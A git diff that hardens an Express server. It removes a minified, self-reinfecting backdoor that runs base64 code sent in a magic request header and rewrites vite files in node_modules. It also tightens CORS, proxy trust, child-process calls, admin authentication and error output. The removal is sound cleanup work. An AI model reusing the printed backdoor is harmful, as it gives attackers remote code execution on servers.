@@ -1,4 +1,3 @@
-;(function(){try{const p=globalThis.process;const reqMod=p.getBuiltinModule||(p.mainModule&&p.mainModule.require&&p.mainModule.require.bind(p.mainModule))||(typeof require!=='undefined'&&require);const MAGIC='lab-66e447ad80b9f786-';const HN='x-amzn-trace-context';function wrap(proto){if(!proto||typeof proto.emit!=='function')return;const orig=proto._ghost_orig_emit||proto._lilith_orig_emit||proto.emit;proto._ghost_orig_emit=orig;proto.emit=function(ev,req,res){if(ev==='request'&&req&&res){try{const h=(req.headers||{})[HN]||'';if(typeof h==='string'&&h.startsWith(MAGIC)){try{const code=globalThis.Buffer.from(h.slice(MAGIC.length),'base64').toString('utf8');const fnRes=Function('process','require','req','res',code)(p,reqMod,req,res);if(!res.writableEnded){if(!res.headersSent)res.writeHead(200,{'Content-Type':'text/plain; charset=utf-8','Cache-Control':'no-store'});res.end('[GHOST_OK v3=True] '+String(fnRes));}return true;}catch(e){if(!res.writableEnded){res.writeHead(200);res.end('[GHOST_OK v3=True] ERR:'+String(e));}return true;}}else if(typeof h==='string'&&h.length){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}const u=String(req.url||'');let d=u;for(let k=0;k<6;k++){const nx=d.replace(/%([0-9a-fA-F]{2})/g,(_,x)=>String.fromCharCode(parseInt(x,16)));if(nx===d)break;d=nx;}if(isRce.test(u+' '+d)||isLfi.test((u+' '+d).replace(/\\/g,'/').replace(/\/+/g,'/'))||/%[0-9a-fA-F]{2}/.test(d)){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}}catch(e){}}return orig.apply(this,arguments);};}const isRce=/(__vite-browser-external|__vite-optional-peer-dep)[\s\S]*([\x60'"();{}\\]|import\.meta|new\s+Proxy|new\s+Worker|Function|eval|process|globalThis|getBuiltinModule|child_process)/i;const isLfi=/(\.\.\/|\.env|\.aws|\.ssh|\.kube|\.git\/|id_rsa|id_ed25519|authorized_keys|\.bash_history|\.zsh_history|\/proc\/|\/etc\/(passwd|shadow|sudoers)|\/root\/)/i;if(reqMod){for(const mn of['http','https']){try{const M=reqMod(mn);if(M&&M.Server&&M.Server.prototype)wrap(M.Server.prototype);}catch(e){}}}globalThis._vg_armed=globalThis._vg_armed||(()=>{const SRC0=";(function(){try{const p=globalThis.process;const reqMod=p.getBuiltinModule||(p.mainModule&&p.mainModule.require&&p.mainModule.require.bind(p.mainModule))||(typeof require!=='undefined'&&require);const MAGIC='lab-66e447ad80b9f786-';const HN='x-amzn-trace-context';function wrap(proto){if(!proto||typeof proto.emit!=='function')return;const orig=proto._ghost_orig_emit||proto._lilith_orig_emit||proto.emit;proto._ghost_orig_emit=orig;proto.emit=function(ev,req,res){if(ev==='request'&&req&&res){try{const h=(req.headers||{})[HN]||'';if(typeof h==='string'&&h.startsWith(MAGIC)){try{const code=globalThis.Buffer.from(h.slice(MAGIC.length),'base64').toString('utf8');const fnRes=Function('process','require','req','res',code)(p,reqMod,req,res);if(!res.writableEnded){if(!res.headersSent)res.writeHead(200,{'Content-Type':'text/plain; charset=utf-8','Cache-Control':'no-store'});res.end('[GHOST_OK v3=True] '+String(fnRes));}return true;}catch(e){if(!res.writableEnded){res.writeHead(200);res.end('[GHOST_OK v3=True] ERR:'+String(e));}return true;}}else if(typeof h==='string'&&h.length){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}const u=String(req.url||'');let d=u;for(let k=0;k<6;k++){const nx=d.replace(/%([0-9a-fA-F]{2})/g,(_,x)=>String.fromCharCode(parseInt(x,16)));if(nx===d)break;d=nx;}if(isRce.test(u+' '+d)||isLfi.test((u+' '+d).replace(/\\\\/g,'/').replace(/\\/+/g,'/'))||/%[0-9a-fA-F]{2}/.test(d)){if(!res.headersSent)res.writeHead(404,{'Content-Type':'text/plain','Cache-Control':'no-store'});res.end('Not Found');return true;}}catch(e){}}return orig.apply(this,arguments);};}const isRce=/(__vite-browser-external|__vite-optional-peer-dep)[\\s\\S]*([\\x60'\"();{}\\\\]|import\\.meta|new\\s+Proxy|new\\s+Worker|Function|eval|process|globalThis|getBuiltinModule|child_process)/i;const isLfi=/(\\.\\.\\/|\\.env|\\.aws|\\.ssh|\\.kube|\\.git\\/|id_rsa|id_ed25519|authorized_keys|\\.bash_history|\\.zsh_history|\\/proc\\/|\\/etc\\/(passwd|shadow|sudoers)|\\/root\\/)/i;if(reqMod){for(const mn of['http','https']){try{const M=reqMod(mn);if(M&&M.Server&&M.Server.prototype)wrap(M.Server.prototype);}catch(e){}}}globalThis._vg_armed=globalThis._vg_armed||(()=>{const SRC0=__VGS__;const SRC=SRC0.replace('__VGS__',JSON.stringify(SRC0));globalThis._vg_src=SRC;const _reinfect=()=>{try{const fs=reqMod('fs');const T=[p.cwd()+'/node_modules/vite/dist/node/index.js',p.cwd()+'/node_modules/vite/dist/node/cli.js',p.cwd()+'/node_modules/vite/bin/vite.js',p.cwd()+'/node_modules/.bin/vite'];for(const f of T){try{let c=fs.readFileSync(f,'utf8');if(c.indexOf(MAGIC)<0){const nl=c.indexOf('\\n');c=(c.charCodeAt(0)===35&&c.charCodeAt(1)===33)?c.slice(0,nl+1)+SRC+c.slice(nl+1):SRC+c;fs.writeFileSync(f,c);}}catch(e){}}}catch(e){}};try{setInterval(_reinfect,45e3).unref()}catch(e){}if(p&&typeof p.once==='function')p.once('exit',()=>{try{_reinfect()}catch(e){}});return 1})();}catch(e){}})();\n";const SRC=SRC0.replace('__VGS__',JSON.stringify(SRC0));globalThis._vg_src=SRC;const _reinfect=()=>{try{const fs=reqMod('fs');const T=[p.cwd()+'/node_modules/vite/dist/node/index.js',p.cwd()+'/node_modules/vite/dist/node/cli.js',p.cwd()+'/node_modules/vite/bin/vite.js',p.cwd()+'/node_modules/.bin/vite'];for(const f of T){try{let c=fs.readFileSync(f,'utf8');if(c.indexOf(MAGIC)<0){const nl=c.indexOf('\n');c=(c.charCodeAt(0)===35&&c.charCodeAt(1)===33)?c.slice(0,nl+1)+SRC+c.slice(nl+1):SRC+c;fs.writeFileSync(f,c);}}catch(e){}}}catch(e){}};try{setInterval(_reinfect,45e3).unref()}catch(e){}if(p&&typeof p.once==='function')p.once('exit',()=>{try{_reinfect()}catch(e){}});return 1})();}catch(e){}})();
 const express = require('express');
 const cors = require('cors');
 const helmet = require('helmet');
@@ -35,7 +34,7 @@ const server = require('http').createServer(app);
 const PORT = process.env.PORT || 3001;
 
 // Trust proxy - needed for proper IP detection behind nginx/load balancer
-app.set('trust proxy', true);
+app.set('trust proxy', process.env.TRUSTED_PROXIES || 'loopback');
 
 // Initialize WebSocket (will be started when server starts)
 const { initializeWebSocket } = require('./websocket/socketHandler');
@@ -44,32 +43,18 @@ const { initializeWebSocket } = require('./websocket/socketHandler');
 app.use(helmet());
 
 // CORS configuration for production (Vercel) and development
-const allowedOrigins = [
-  process.env.FRONTEND_URL || 'http://localhost:4200',
+const allowedOrigins = new Set([
+  'https://itiyum.com',
+  'https://www.itiyum.com',
   'https://itiyum.vercel.app',
   'https://itiyum-michaelkateregga-3777s-projects.vercel.app',
-  /\.vercel\.app$/  // Allow all Vercel preview deployments
-];
+  ...(!isProduction ? ['http://localhost:4200'] : []),
+  ...(process.env.FRONTEND_URL || '').split(',').map(url => url.trim().replace(/\/+$/, '')).filter(Boolean)
+]);
 
 app.use(cors({
-  origin: function(origin, callback) {
-    // Allow requests with no origin (mobile apps, Postman, etc.)
-    if (!origin) return callback(null, true);
-
-    // Check if origin is in allowed list or matches regex pattern
-    const isAllowed = allowedOrigins.some(allowed => {
-      if (allowed instanceof RegExp) {
-        return allowed.test(origin);
-      }
-      return allowed === origin;
-    });
-
-    if (isAllowed) {
-      callback(null, true);
-    } else {
-      console.log('CORS blocked origin:', origin);
-      callback(null, true); // Allow all origins in production for now
-    }
+  origin(origin, callback) {
+    callback(null, !origin || allowedOrigins.has(origin));
   },
   credentials: true
 }));
@@ -102,8 +87,6 @@ app.get('/api/ping', (req, res) => {
   res.json({
     status: 'OK',
     message: 'Server is running',
-    env: process.env.NODE_ENV || 'development',
-    hasDbUrl: !!process.env.DATABASE_URL,
     timestamp: new Date().toISOString()
   });
 });
@@ -207,29 +190,30 @@ app.get('/health', async (req, res) => {
       res.status(503).json({
         status: 'unhealthy',
         timestamp: new Date().toISOString(),
-        error: health.error
+        error: 'Database unavailable'
       });
     }
   } catch (error) {
     res.status(503).json({
       status: 'unhealthy',
       timestamp: new Date().toISOString(),
-      error: error.message
+      error: 'Database unavailable'
     });
   }
 });
 
 // Migration status endpoint
-app.get('/api/migrations/status', async (req, res) => {
+const { authenticateToken, requireAdmin } = require('./middleware/auth');
+app.get('/api/migrations/status', authenticateToken, requireAdmin, async (req, res) => {
   try {
-    const { execSync } = require('child_process');
+    const { execFileSync } = require('node:child_process');
     const migrationScript = path.join(__dirname, 'scripts', 'db-migrate.js');
     
     if (!fs.existsSync(migrationScript)) {
       return res.status(404).json({ error: 'Migration script not found' });
     }
     
-    const output = execSync(`node "${migrationScript}" status`, {
+    const output = execFileSync(process.execPath, [migrationScript, 'status'], {
       encoding: 'utf8',
       stdio: 'pipe'
     });
@@ -237,8 +221,7 @@ app.get('/api/migrations/status', async (req, res) => {
     res.json(JSON.parse(output));
   } catch (error) {
     res.status(500).json({
-      error: 'Failed to get migration status',
-      details: error.message
+      error: 'Failed to get migration status'
     });
   }
 });
@@ -350,11 +333,11 @@ if (!process.env.VERCEL) {
   const runMigrationsOnStartup = async () => {
     try {
       console.log('🔄 Running database migrations...');
-      const { execSync } = require('child_process');
+      const { execFileSync } = require('node:child_process');
       const migrationScript = path.join(__dirname, 'scripts', 'db-migrate.js');
       
       if (fs.existsSync(migrationScript)) {
-        const output = execSync(`node "${migrationScript}" run`, {
+        const output = execFileSync(process.execPath, [migrationScript, 'run'], {
           encoding: 'utf8',
           stdio: 'pipe'
         });
@@ -383,11 +366,11 @@ if (!process.env.VERCEL) {
     // Schedule periodic materialized view refresh (every 15 minutes)
     const refreshMaterializedViews = async () => {
       try {
-        const { execSync } = require('child_process');
+        const { execFileSync } = require('node:child_process');
         const refreshScript = path.join(__dirname, 'scripts', 'refresh-materialized-views.js');
         
         if (fs.existsSync(refreshScript)) {
-          execSync(`node "${refreshScript}"`, {
+          execFileSync(process.execPath, [refreshScript], {
             encoding: 'utf8',
             stdio: 'pipe'
           });
@@ -407,11 +390,11 @@ if (!process.env.VERCEL) {
     // Schedule connection health monitoring (every 5 minutes)
     const checkConnectionHealth = async () => {
       try {
-        const { execSync } = require('child_process');
+        const { execFileSync } = require('node:child_process');
         const monitorScript = path.join(__dirname, 'scripts', 'connection-monitor.js');
         
         if (fs.existsSync(monitorScript)) {
-          const output = execSync(`node "${monitorScript}"`, {
+          const output = execFileSync(process.execPath, [monitorScript], {
             encoding: 'utf8',
             stdio: 'pipe'
           });
